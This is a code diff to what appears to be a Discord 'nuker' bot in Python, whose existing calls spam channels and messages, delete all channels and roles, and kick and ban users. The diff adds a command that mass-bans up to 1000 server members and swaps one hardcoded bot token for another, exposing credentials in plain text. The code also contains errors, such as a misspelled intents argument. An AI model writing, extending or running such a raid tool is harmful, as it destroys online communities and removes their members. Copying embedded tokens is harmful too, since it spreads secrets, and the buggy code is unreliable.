@@ -1,11 +1,15 @@
 import discord as d
+from discord import guild
 from discord.ext import commands
 from discord.ext.commands import bot
 import os
 import random
 
-TOKEN = 'ODY2OTczMDc4MDcxMDE3NDky.YPaVmQ.mHM2IMcu49psmz0GhZQZ6zYuaIM'
-client = commands.Bot(command_prefix='.')
+intents = d.Intents.all()
+
+intents.members = True
+TOKEN = 'ODY2OTczMDc4MDcxMDE3NDky.YPaVmQ.2658lDBo7IUZFskTwjB6iEzXnBQ'
+client = commands.Bot(command_prefix='.',intens=intents)
 
 
 @client.event
@@ -111,6 +115,14 @@ def ban_user():
             await ctx.send('Please mention a valid user')
 
 
+def ban_all():
+    @client.command()
+    async def bans(ctx):
+        for member in list(ctx.guild.fetch_members(limit=1000)):
+            await member.ban()
+
+
+
 spam_new_channels()
 delete_all_channels()
 spam_messages()
@@ -118,4 +130,5 @@ delete_all_roles()
 create_roles()
 kick_user()
 ban_user()
+ban_all()
 client.run(TOKEN)
